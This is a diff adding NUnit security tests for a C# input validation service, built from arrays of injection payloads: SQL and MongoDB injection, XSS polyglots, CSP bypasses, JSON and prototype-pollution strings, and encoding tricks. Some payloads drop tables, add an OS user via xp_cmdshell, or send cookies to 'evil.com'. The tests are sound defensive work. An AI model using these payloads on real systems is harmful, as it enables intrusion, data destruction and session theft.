@@ -552,6 +552,320 @@ namespace SafeVault.Tests
 
         #endregion
 
+        #region Advanced SQL Injection Tests
+
+        [Test]
+        [Category("SQLInjection")]
+        public void TestSQLInjection_SecondOrderAttacks_ShouldBeBlocked()
+        {
+            // Arrange - Second-order SQL injection (stored malicious data)
+            var maliciousInputs = new[]
+            {
+                "admin'; INSERT INTO Comments VALUES ('malicious', '-- stored injection'); --",
+                "user\"; UPDATE Users SET password='hacked' WHERE id=1; --",
+                "test'; CREATE TRIGGER evil_trigger AFTER INSERT ON Users FOR EACH ROW BEGIN INSERT INTO malicious_log VALUES (NEW.username); END; --",
+                "admin\\\"; DECLARE @cmd VARCHAR(255); SET @cmd = 'xp_cmdshell(\"net user hacker password /add\")'; EXEC(@cmd); --"
+            };
+
+            // Act & Assert
+            foreach (var input in maliciousInputs)
+            {
+                var isValid = _validationService!.IsValidInput(input);
+                var containsMalicious = _validationService.ContainsMaliciousContent(input);
+                
+                Assert.That(isValid, Is.False, $"Second-order SQL injection should be detected: {input}");
+                Assert.That(containsMalicious, Is.True, $"Malicious content should be flagged: {input}");
+            }
+        }
+
+        [Test]
+        [Category("SQLInjection")]
+        public void TestSQLInjection_AdvancedBypassTechniques_ShouldBeBlocked()
+        {
+            // Arrange - Advanced SQL injection bypass techniques
+            var maliciousInputs = new[]
+            {
+                // Case variation bypass attempts
+                "AdMiN' UnIoN SeLeCt * FrOm UsErS --",
+                "user' AaAaAaAa' OR '1'='1' AaAaAaAa --",
+                // Whitespace obfuscation
+                "admin'/**/UNION/**/SELECT/**/--",
+                "user'  \t\r\n  UNION  \t\r\n  SELECT  \t\r\n  --",
+                // Inline comments
+                "admin'/*comment*/OR/*comment*/'1'='1'/*comment*/--",
+                "user'/**/AND/**/1=1/**/--",
+                // Functions to bypass filters
+                "admin' AND ASCII(SUBSTRING((SELECT password FROM Users WHERE username='admin'),1,1))>64 --",
+                "user' AND CHAR(65)=CHAR(65) --",
+                // Hex encoding
+                "admin' AND 0x41=0x41 --",
+                // Concatenation bypass
+                "admin' AND 'a'||'dmin' = 'admin' --",
+                "user' AND CONCAT('ad','min') = 'admin' --"
+            };
+
+            // Act & Assert
+            foreach (var input in maliciousInputs)
+            {
+                var isValid = _validationService!.IsValidInput(input);
+                var containsMalicious = _validationService.ContainsMaliciousContent(input);
+                
+                Assert.That(isValid, Is.False, $"Advanced SQL bypass should be detected: {input}");
+                Assert.That(containsMalicious, Is.True, $"Malicious content should be flagged: {input}");
+            }
+        }
+
+        [Test]
+        [Category("SQLInjection")]
+        public void TestNoSQLInjection_MongoDBAttacks_ShouldBeBlocked()
+        {
+            // Arrange - NoSQL injection patterns for MongoDB
+            var maliciousInputs = new[]
+            {
+                "admin'; db.users.drop(); //",
+                "user'; db.users.find(); //",
+                "test'; db.runCommand({shutdown:1}); //",
+                "admin\"; return true; var x=\"",
+                "user\"; this.password.match(/.*/) //",
+                "admin'; var date=new Date(); do{curDate = new Date();}while(curDate-date<10000); //",
+                "{$ne: null}",
+                "{$gt: ''}",
+                "{$where: 'sleep(5000)'}",
+                "'; return 'a'=='a' && ''=='",
+                "admin\"; return true; //",
+                "user\\'; return this.username == this.username && this.password//",
+            };
+
+            // Act & Assert
+            foreach (var input in maliciousInputs)
+            {
+                var isValid = _validationService!.IsValidInput(input);
+                var containsMalicious = _validationService.ContainsMaliciousContent(input);
+                
+                Assert.That(isValid, Is.False, $"NoSQL injection should be detected: {input}");
+                Assert.That(containsMalicious, Is.True, $"Malicious content should be flagged: {input}");
+            }
+        }
+
+        #endregion
+
+        #region Advanced XSS Tests
+
+        [Test]
+        [Category("XSS")]
+        public void TestXSS_PolyglotPayloads_ShouldBeBlocked()
+        {
+            // Arrange - Polyglot payloads that work in multiple contexts
+            var maliciousInputs = new[]
+            {
+                "javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/\"/+/onmouseover=1/+/[*/[]/+alert(1)//'>",
+                "\"><script>alert(String.fromCharCode(88,83,83))</script>",
+                "'><script>alert('XSS')</script><input type='",
+                "\";alert('XSS');//",
+                "';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//\";",
+                "'';!--\"<XSS>=&{()}",
+                "<img src=\"x\" onerror=\"&#0000106&#0000097&#0000118&#0000097&#0000115&#0000099&#0000114&#0000105&#0000112&#0000116&#0000058&#0000097&#0000108&#0000101&#0000114&#0000116&#0000040&#0000039&#0000088&#0000083&#0000083&#0000039&#0000041\">",
+                "javascript:alert('XSS')//\";alert('XSS');//'></script><script>alert('XSS')</script>=&{}"
+            };
+
+            // Act & Assert
+            foreach (var input in maliciousInputs)
+            {
+                var isValid = _validationService!.IsValidInput(input);
+                var containsMalicious = _validationService.ContainsMaliciousContent(input);
+                
+                Assert.That(isValid, Is.False, $"Polyglot XSS should be detected: {input}");
+                Assert.That(containsMalicious, Is.True, $"Malicious content should be flagged: {input}");
+            }
+        }
+
+        [Test]
+        [Category("XSS")]
+        public void TestXSS_CSPBypassAttempts_ShouldBeBlocked()
+        {
+            // Arrange - Content Security Policy bypass attempts
+            var maliciousInputs = new[]
+            {
+                // Using data: URIs
+                "<iframe src=\"data:text/html,<script>alert('XSS')</script>\"></iframe>",
+                "<object data=\"data:text/html,<script>alert('XSS')</script>\"></object>",
+                // Using JSONP callbacks
+                "callback=alert;callback('XSS');",
+                // Using base tag manipulation
+                "<base href=\"javascript:alert('XSS');//\">",
+                // Using link prefetch
+                "<link rel=\"prefetch\" href=\"javascript:alert('XSS')\">",
+                // Using meta refresh
+                "<meta http-equiv=\"refresh\" content=\"0;url=javascript:alert('XSS')\">",
+                // Using import statements  
+                "<link rel=\"import\" href=\"data:text/html,<script>alert('XSS')</script>\">",
+                // Using service worker registration
+                "<script>navigator.serviceWorker.register('data:application/javascript,alert(\"XSS\")')</script>"
+            };
+
+            // Act & Assert
+            foreach (var input in maliciousInputs)
+            {
+                var isValid = _validationService!.IsValidInput(input);
+                var containsMalicious = _validationService.ContainsMaliciousContent(input);
+                
+                Assert.That(isValid, Is.False, $"CSP bypass attempt should be detected: {input}");
+                Assert.That(containsMalicious, Is.True, $"Malicious content should be flagged: {input}");
+            }
+        }
+
+        [Test]
+        [Category("XSS")]
+        public void TestXSS_StoredXSSPatterns_ShouldBeBlocked()
+        {
+            // Arrange - Stored XSS patterns that could persist in database
+            var maliciousInputs = new[]
+            {
+                // Comments with XSS
+                "Great article! <script>alert('Stored XSS')</script>",
+                "Nice post <img src=x onerror=alert('Stored')>",
+                // Profile information with XSS
+                "John Doe<script>document.location='http://evil.com/steal?cookie='+document.cookie</script>",
+                // Bio/description with XSS
+                "Web developer <svg onload=alert('Bio XSS')>",
+                // Hidden XSS in attributes
+                "search\" autofocus onfocus=alert('Stored') x=\"",
+                // XSS in style attributes
+                "color: red; background: url('javascript:alert(\"Stored\")')",
+                // XSS using CSS expressions
+                "width: expression(alert('CSS XSS'))",
+            };
+
+            // Act & Assert
+            foreach (var input in maliciousInputs)
+            {
+                var isValid = _validationService!.IsValidInput(input);
+                var containsMalicious = _validationService.ContainsMaliciousContent(input);
+                var sanitized = _validationService.SanitizeInput(input);
+                
+                Assert.That(isValid, Is.False, $"Stored XSS should be detected: {input}");
+                Assert.That(containsMalicious, Is.True, $"Malicious content should be flagged: {input}");
+                Assert.That(sanitized, Does.Not.Contain("<script>"), $"Sanitized content should not contain executable script tags: {input}");
+                Assert.That(sanitized, Does.Not.Contain("<img"), $"Sanitized content should not contain executable img tags: {input}");
+                Assert.That(sanitized, Does.Not.Contain("onfocus="), $"Sanitized content should not contain event handlers: {input}");
+                // Only check for encoded tags if the input contained HTML-like characters
+                if (input.Contains("<") || input.Contains(">"))
+                {
+                    Assert.That(sanitized.Contains("&lt;") || sanitized.Contains("&gt;"), Is.True, $"Sanitized content should contain encoded HTML tags: {input}");
+                }
+            }
+        }
+
+        #endregion
+
+        #region JSON and API Injection Tests
+
+        [Test]
+        [Category("JSONInjection")]
+        public void TestJSONInjection_ShouldBeBlocked()
+        {
+            // Arrange - JSON injection attempts
+            var maliciousInputs = new[]
+            {
+                // Breaking out of JSON context
+                "\",\"isAdmin\":true,\"x\":\"",
+                "\"},\"isAdmin\":true,\"x\":{\"y\":\"",
+                // JSON with XSS
+                "\"><script>alert('JSON XSS')</script><!--",
+                // JSON with function calls
+                "\",\"callback\":\"alert('JSON injection')\",\"x\":\"",
+                // JSONP callback manipulation
+                "callback\";alert('JSONP');//",
+                // JSON with SQL injection
+                "\",\"query\":\"'; DROP TABLE Users; --\",\"x\":\"",
+                // Prototype pollution
+                "\",\"__proto__\":{\"isAdmin\":true},\"x\":\"",
+                "constructor.prototype.isAdmin=true",
+            };
+
+            // Act & Assert
+            foreach (var input in maliciousInputs)
+            {
+                var isValid = _validationService!.IsValidInput(input);
+                var containsMalicious = _validationService.ContainsMaliciousContent(input);
+                
+                Assert.That(isValid, Is.False, $"JSON injection should be detected: {input}");
+                Assert.That(containsMalicious, Is.True, $"Malicious content should be flagged: {input}");
+            }
+        }
+
+        #endregion
+
+        #region Additional Encoding and Bypass Tests
+
+        [Test]
+        [Category("BypassAttempts")]
+        public void TestAdvancedEncodingBypass_ShouldBeBlocked()
+        {
+            // Arrange - Advanced encoding bypass attempts
+            var maliciousInputs = new[]
+            {
+                // Triple URL encoding
+                "%25253Cscript%25253Ealert(1)%25253C/script%25253E",
+                // Mixed encoding types
+                "%u003Cscript%u003Ealert('XSS')%u003C/script%u003E",
+                // UTF-7 encoding
+                "+ADw-script+AD4-alert('XSS')+ADw-/script+AD4-",
+                // Base64 in data URI
+                "data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4=",
+                // ROT13 obfuscation
+                "&lt;fpevcg&gt;nyreg('KFF')&lt;/fpevcg&gt;",
+                // Octal encoding
+                "\\74\\163\\143\\162\\151\\160\\164\\76\\141\\154\\145\\162\\164\\50\\47\\130\\123\\123\\47\\51\\74\\57\\163\\143\\162\\151\\160\\164\\76",
+                // Decimal HTML entities
+                "&#60;&#115;&#99;&#114;&#105;&#112;&#116;&#62;&#97;&#108;&#101;&#114;&#116;&#40;&#39;&#88;&#83;&#83;&#39;&#41;&#60;&#47;&#115;&#99;&#114;&#105;&#112;&#116;&#62;",
+                // Case mixing with encoding
+                "%3cScRiPt%3eAlErT('XSS')%3c/ScRiPt%3e"
+            };
+
+            // Act & Assert
+            foreach (var input in maliciousInputs)
+            {
+                var isValid = _validationService!.IsValidInput(input);
+                var containsMalicious = _validationService.ContainsMaliciousContent(input);
+                
+                Assert.That(isValid, Is.False, $"Advanced encoding bypass should be detected: {input}");
+                Assert.That(containsMalicious, Is.True, $"Malicious content should be flagged: {input}");
+            }
+        }
+
+        [Test]
+        [Category("BypassAttempts")]
+        public void TestNullByteAndControlCharBypass_ShouldBeBlocked()
+        {
+            // Arrange - Null byte and control character bypass attempts
+            var maliciousInputs = new[]
+            {
+                "admin\x00' OR '1'='1",
+                "user\u0000'; DROP TABLE Users; --", 
+                "<script\x00>alert('XSS')</script>",
+                "javascript\x00:alert('XSS')",
+                "admin\x01' UNION SELECT * FROM Users --",
+                "test\x1f'; INSERT INTO Users VALUES ('hack'); --",
+                "user\x7f' OR 1=1 --",
+                "admin\x09' AND\x0a1=1\x0d--",
+                "script\x00:alert('XSS')",
+                "java\x00script:alert('XSS')"
+            };
+
+            // Act & Assert
+            foreach (var input in maliciousInputs)
+            {
+                var isValid = _validationService!.IsValidInput(input);
+                var containsMalicious = _validationService.ContainsMaliciousContent(input);
+                
+                Assert.That(isValid, Is.False, $"Null byte bypass should be detected: {input}");
+                Assert.That(containsMalicious, Is.True, $"Malicious content should be flagged: {input}");
+            }
+        }
+
+        #endregion
+
         #region Positive Security Tests
 
         [Test]
